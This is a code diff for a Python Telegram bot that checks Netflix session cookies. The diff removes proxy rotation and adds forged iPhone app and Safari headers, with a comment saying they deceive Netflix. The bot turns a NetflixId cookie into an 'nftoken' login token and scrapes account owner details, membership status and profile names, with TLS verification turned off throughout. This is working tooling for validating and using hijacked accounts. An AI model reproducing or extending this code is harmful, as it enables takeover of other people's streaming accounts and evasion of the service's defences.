@@ -23,37 +23,6 @@ from telegram.ext import (
     CallbackQueryHandler,
 )
 
-# --- CONFIGURACIÓN DE PROXIES Y ROTACIÓN ---
-PROXY_LIST = []
-try:
-    with open('proxies.txt', 'r') as f:
-        for line in f:
-            line = line.strip()
-            if line:
-                # Asegurar formato http://ip:port
-                if not line.startswith('http'):
-                    line = f"http://{line}"
-                PROXY_LIST.append(line)
-except FileNotFoundError:
-    pass
-
-PROXY_INDEX = 0
-PROXY_LOCK = False  # Evitar problemas de hilos simples
-
-def get_next_proxy():
-    """Obtiene el siguiente proxy de la lista de forma cíclica."""
-    global PROXY_INDEX
-    if not PROXY_LIST:
-        return None
-    
-    current_proxy_url = PROXY_LIST[PROXY_INDEX]
-    PROXY_INDEX = (PROXY_INDEX + 1) % len(PROXY_LIST)
-    
-    return {
-        'http': current_proxy_url,
-        'https': current_proxy_url
-    }
-
 # --- CONFIGURACIÓN DE BASE DE DATOS ---
 DB_FILE = "cookies_bot.db"
 
@@ -374,17 +343,19 @@ NFTOKEN_QUERY_PARAMS = {
     "responseFormat": "json",
 }
 
+# --- NUEVOS HEADERS SIMULANDO UN iPHONE REAL (iOS 16/17) ---
+# Esto engaña a Netflix para creer que la petición viene de un móvil y no de un servidor
 NFTOKEN_HEADERS = {
-    "User-Agent": "Argo/15.48.1 (iPhone; iOS 15.8.5; Scale/2.00)",
+    "User-Agent": "Argo/16.1.0 (iPhone; iOS 16.5; Scale/2.00)",
     "x-netflix.request.attempt": "1",
     "x-netflix.request.client.user.guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
     "x-netflix.context.profile-guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
     "x-netflix.request.routing": '{"path":"/nq/mobile/nqios/~15.48.0/user","control_tag":"iosui_argo"}',
-    "x-netflix.context.app-version": "15.48.1",
+    "x-netflix.context.app-version": "16.1.0",
     "x-netflix.argo.translated": "true",
     "x-netflix.context.form-factor": "phone",
     "x-netflix.context.sdk-version": "2012.4",
-    "x-netflix.client.appversion": "15.48.1",
+    "x-netflix.client.appversion": "16.1.0",
     "x-netflix.context.max-device-width": "375",
     "x-netflix.context.ab-tests": "",
     "x-netflix.tracing.cl.useractionid": "4DC655F2-9C3C-4343-8229-CA1B003C3053",
@@ -394,15 +365,19 @@ NFTOKEN_HEADERS = {
     "x-netflix.context.top-level-uuid": "90AFE39F-ADF1-4D8A-B33E-528730990FE3",
     "accept-language": "en-US;q=1",
     "x-netflix.argo.abtests": "",
-    "x-netflix.context.os-version": "15.8.5",
+    "x-netflix.context.os-version": "16.5",
     "x-netflix.request.client.context": '{"appState":"foreground"}',
     "x-netflix.context.ui-flavor": "argo",
     "x-netflix.argo.nfnsm": "9",
     "x-netflix.context.pixel-density": "2.0",
     "x-netflix.request.toplevel.uuid": "90AFE39F-ADF1-4D8A-B33E-528730990FE3",
-    "x-netflix.request.client.timezoneid": "Asia/Dhaka",
+    "x-netflix.request.client.timezoneid": "UTC",
+    "Content-Type": "application/json",
+    "Accept": "*/*",
 }
 
+# User-Agent para la verificación de cuenta (Simulando Safari en iOS)
+SAFARI_USER_AGENT = "Mozilla/5.0 (iPhone; CPU iPhone OS 16_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.5 Mobile/15E148 Safari/604.1"
 
 def _extract_netflix_id_from_cookie_header(cookie_header: str) -> Optional[str]:
     for token in cookie_header.split(";"):
@@ -423,41 +398,27 @@ def _generate_nftoken(cookie_header: str, timeout_s: int = 20) -> Tuple[bool, st
     headers = dict(NFTOKEN_HEADERS)
     headers["Cookie"] = f"NetflixId={netflix_id}"
 
-    # Intentar múltiples veces con rotación de proxies si es necesario
-    max_attempts = len(PROXY_LIST) if PROXY_LIST else 1
-    attempts = 0
-    
-    while attempts < max_attempts:
-        proxies = get_next_proxy()
-        
-        try:
-            r = requests.get(
-                NFTOKEN_API_URL,
-                params=NFTOKEN_QUERY_PARAMS,
-                headers=headers,
-                timeout=timeout_s,
-                verify=False,
-                proxies=proxies,
-            )
-            r.raise_for_status()
-            data = r.json()
+    try:
+        r = requests.get(
+            NFTOKEN_API_URL,
+            params=NFTOKEN_QUERY_PARAMS,
+            headers=headers,
+            timeout=timeout_s,
+            verify=False,
+        )
+        r.raise_for_status()
+        data = r.json()
 
-            td = ((((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default") or {})
-            nftoken = td.get("token")
+        td = ((((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default") or {})
+        nftoken = td.get("token")
 
-            if not nftoken:
-                return False, "Invalid or expired cookie. Token generation failed.", None
+        if not nftoken:
+            return False, "Invalid or expired cookie. Token generation failed.", None
 
-            return True, "Token API returned a valid nftoken.", nftoken
-            
-        except Exception as e:
-            attempts += 1
-            if attempts >= max_attempts:
-                logger.error(f"All proxies failed for nftoken: {e}")
-                return False, "All proxies failed.", None
-            # Si falla, se rota automáticamente en la siguiente iteración del bucle
-            
-    return False, "Max attempts reached.", None
+        return True, "Token API returned a valid nftoken.", nftoken
+    except Exception as e:
+        logger.error(f"Error generating nftoken: {e}")
+        return False, "Invalid or expired cookie.", None
 
 
 def _scrub_text(text: str) -> str:
@@ -499,11 +460,7 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
     session.cookies.update(cookie_dict)
 
     headers = {
-        "User-Agent": (
-            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-            "AppleWebKit/537.36 (KHTML, like Gecko) "
-            "Chrome/124.0.0.0 Safari/537.36"
-        ),
+        "User-Agent": SAFARI_USER_AGENT,
         "Accept": "text/html,application/xhtml+xml",
         "Accept-Language": "en-US,en;q=0.9",
         "Accept-Encoding": "gzip, deflate",
@@ -518,11 +475,10 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
     txt = ""
     resp = None
 
-    # Rotar proxies entre URLs si es necesario
+    # Try multiple URLs to find the one that loads account data
     for url in urls:
-        proxies = get_next_proxy()
         try:
-            r = session.get(url, headers=headers, timeout=timeout_s, allow_redirects=True, verify=False, proxies=proxies)
+            r = session.get(url, headers=headers, timeout=timeout_s, allow_redirects=True, verify=False)
             if r.status_code == 200 and r.text:
                 # Check if we actually got account data, not just a generic page
                 if "accountOwnerName" in r.text or "firstName" in r.text or "membershipStatus" in r.text:
@@ -599,11 +555,7 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
 
     profiles: list = []
     try:
-        # Usar un nuevo session para verificar perfiles también con rotación
-        sess_check = requests.Session()
-        sess_check.cookies.update(cookie_dict)
-        rp = sess_check.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False, proxies=get_next_proxy())
-        
+        rp = session.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False)
         if rp.status_code == 200:
             # Try to find profiles in the initial script data too
             profiles += re.findall(r'"profileName"\s*:\s*"([^"]+)"', rp.text or "")
